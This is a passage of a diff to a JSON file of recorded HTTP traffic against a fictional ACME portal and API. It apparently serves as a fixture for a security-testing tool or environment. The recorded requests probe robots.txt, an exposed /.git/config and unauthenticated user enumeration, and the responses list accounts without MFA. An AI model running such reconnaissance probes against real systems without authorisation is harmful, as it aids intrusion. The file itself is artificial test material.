+  "response": "HTTP 401\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 36\nServer: nginx/1.25.3\n\n{\n  \"error\": \"invalid credentials\"\n}"
  },
- "/api/traffic/1795570964-0011": {
-  "id": "1795570964-0011",
+ "/api/traffic/1796436508-0010": {
+  "id": "1796436508-0010",
   "request": "GET /api/v2/users HTTP/1.1\nHost: api.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 359\n\n{\n  \"users\": [\n    {\n      \"id\": 1,\n      \"email\": \"admin@acme.example\",\n      \"role\": \"admin\",\n      \"mfa\": false\n    },\n    {\n      \"id\": 2,\n      \"email\": \"j.doe@acme.example\",\n      \"role\": \"user\",\n      \"mfa\": true\n    },\n    {\n      \"id\": 3,\n      \"email\": \"svc-backup@acme.example\",\n      \"role\": \"service\",\n      \"mfa\": false\n    }\n  ],\n  \"total\": 3\n}"
+  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 359\n\n{\n  \"users\": [\n    {\n      \"id\": 1,\n      \"email\": \"admin@acme.example\",\n      \"role\": \"admin\",\n      \"mfa\": false\n    },\n    {\n      \"id\": 2,\n      \"email\": \"j.doe@acme.example\",\n      \"role\": \"user\",\n      \"mfa\": true\n    },\n    {\n      \"id\": 3,\n      \"email\": \"svc-backup@acme.example\",\n      \"role\": \"service\",\n      \"mfa\": false\n    }\n  ],\n  \"total\": 3\n}"
  },
- "/api/traffic/1795570964-0010": {
-  "id": "1795570964-0010",
-  "request": "GET /api/v2/users/4 HTTP/1.1\nHost: api.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 404\nX-Powered-By: Express\nContent-Length: 26\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: application/json\n\n{\n  \"error\": \"not found\"\n}"
+ "/api/traffic/1796436508-0009": {
+  "id": "1796436508-0009",
+  "request": "GET /api/v2/users/4 HTTP/1.1\nHost: api.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
+  "response": "HTTP 404\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 26\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\n\n{\n  \"error\": \"not found\"\n}"
  },
- "/api/traffic/1795570964-0009": {
-  "id": "1795570964-0009",
-  "request": "GET /api/v2/users/3 HTTP/1.1\nHost: api.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 88\n\n{\n  \"id\": 3,\n  \"email\": \"svc-backup@acme.example\",\n  \"role\": \"service\",\n  \"mfa\": false\n}"
+ "/api/traffic/1796436508-0008": {
+  "id": "1796436508-0008",
+  "request": "GET /api/v2/users/3 HTTP/1.1\nHost: api.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
+  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 88\n\n{\n  \"id\": 3,\n  \"email\": \"svc-backup@acme.example\",\n  \"role\": \"service\",\n  \"mfa\": false\n}"
  },
- "/api/traffic/1795570964-0008": {
-  "id": "1795570964-0008",
-  "request": "GET /api/v2/users/2 HTTP/1.1\nHost: api.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
-  "response": "HTTP 200\nX-Powered-By: Express\nContent-Length: 79\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: application/json\n\n{\n  \"id\": 2,\n  \"email\": \"j.doe@acme.example\",\n  \"role\": \"user\",\n  \"mfa\": true\n}"
+ "/api/traffic/1796436508-0007": {
+  "id": "1796436508-0007",
+  "request": "GET /api/v2/users/2 HTTP/1.1\nHost: api.acme.example\nConnection: close\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\n\n",
+  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 79\n\n{\n  \"id\": 2,\n  \"email\": \"j.doe@acme.example\",\n  \"role\": \"user\",\n  \"mfa\": true\n}"
  },
- "/api/traffic/1795570964-0007": {
-  "id": "1795570964-0007",
+ "/api/traffic/1796436508-0006": {
+  "id": "1796436508-0006",
   "request": "GET /api/v2/users/1 HTTP/1.1\nHost: api.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 81\n\n{\n  \"id\": 1,\n  \"email\": \"admin@acme.example\",\n  \"role\": \"admin\",\n  \"mfa\": false\n}"
+  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: application/json\nX-Powered-By: Express\nContent-Length: 81\n\n{\n  \"id\": 1,\n  \"email\": \"admin@acme.example\",\n  \"role\": \"admin\",\n  \"mfa\": false\n}"
  },
- "/api/traffic/1795570964-0006": {
-  "id": "1795570964-0006",
+ "/api/traffic/1796436508-0005": {
+  "id": "1796436508-0005",
   "request": "GET /.git/config HTTP/1.1\nHost: portal.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
-  "response": "HTTP 200\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/plain\nX-Powered-By: Express\nContent-Length: 97\nServer: nginx/1.25.3\n\n[core]\n\trepositoryformatversion = 0\n[remote \"origin\"]\n\turl = git@git.acme.example:web/portal.git\n"
+  "response": "HTTP 200\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: text/plain\nX-Powered-By: Express\nContent-Length: 97\nServer: nginx/1.25.3\n\n[core]\n\trepositoryformatversion = 0\n[remote \"origin\"]\n\turl = git@git.acme.example:web/portal.git\n"
  },
- "/api/traffic/1795570964-0005": {
-  "id": "1795570964-0005",
-  "request": "GET /login?next=/admin HTTP/1.1\nHost: portal.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/html\nX-Powered-By: Express\nContent-Length: 172\n\n<html><head><title>Sign in | ACME</title></head><body><form method=post action=/api/v2/auth/login><input name=email><input name=password type=password></form></body></html>"
+ "/api/traffic/1796436508-0004": {
+  "id": "1796436508-0004",
+  "request": "GET /admin HTTP/1.1\nHost: portal.acme.example\nConnection: close\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\n\n",
+  "response": "HTTP 302\nContent-Length: 0\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: text/html\nX-Powered-By: Express\nLocation: /login?next=/admin\n\n"
  },
- "/api/traffic/1795570964-0004": {
-  "id": "1795570964-0004",
-  "request": "GET /admin HTTP/1.1\nHost: portal.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 302\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/html\nX-Powered-By: Express\nLocation: /login?next=/admin\nContent-Length: 0\nServer: nginx/1.25.3\n\n"
- },
- "/api/traffic/1795570964-0003": {
-  "id": "1795570964-0003",
+ "/api/traffic/1796436508-0003": {
+  "id": "1796436508-0003",
   "request": "GET /login HTTP/1.1\nHost: portal.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
-  "response": "HTTP 200\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/html\nX-Powered-By: Express\nContent-Length: 172\nServer: nginx/1.25.3\n\n<html><head><title>Sign in | ACME</title></head><body><form method=post action=/api/v2/auth/login><input name=email><input name=password type=password></form></body></html>"
+  "response": "HTTP 200\nContent-Length: 172\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: text/html\nX-Powered-By: Express\n\n<html><head><title>Sign in | ACME</title></head><body><form method=post action=/api/v2/auth/login><input name=email><input name=password type=password></form></body></html>"
  },
- "/api/traffic/1795570964-0002": {
-  "id": "1795570964-0002",
+ "/api/traffic/1796436508-0002": {
+  "id": "1796436508-0002",
   "request": "GET /robots.txt HTTP/1.1\nHost: portal.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/plain\nX-Powered-By: Express\nContent-Length: 58\n\nUser-agent: *\nDisallow: /admin\nDisallow: /api/v2/internal\n"
+  "response": "HTTP 200\nContent-Length: 58\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: text/plain\nX-Powered-By: Express\n\nUser-agent: *\nDisallow: /admin\nDisallow: /api/v2/internal\n"
  },
- "/api/traffic/1795570964-0001": {
-  "id": "1795570964-0001",
-  "request": "GET / HTTP/1.1\nHost: portal.acme.example\nAccept-Encoding: identity\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\n\n",
-  "response": "HTTP 200\nServer: nginx/1.25.3\nDate: Wed, 25 Nov 2026 01:42:44 GMT\nContent-Type: text/html\nX-Powered-By: Express\nContent-Length: 122\n\n<html><head><title>ACME Customer Portal</title></head><body><h1>ACME Portal</h1><a href='/login'>Sign in</a></body></html>"
+ "/api/traffic/1796436508-0001": {
+  "id": "1796436508-0001",
+  "request": "GET / HTTP/1.1\nHost: portal.acme.example\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64)\nConnection: close\nAccept-Encoding: identity\n\n",
+  "response": "HTTP 200\nContent-Length: 122\nServer: nginx/1.25.3\nDate: Sat, 05 Dec 2026 02:08:28 GMT\nContent-Type: text/html\nX-Powered-By: Express\n\n<html><head><title>ACME Customer Portal</title></head><body><h1>ACME Portal</h1><a href='/login'>Sign in</a></body></html>"
  },
  "/api/auth/status": {
   "auth_required": false,
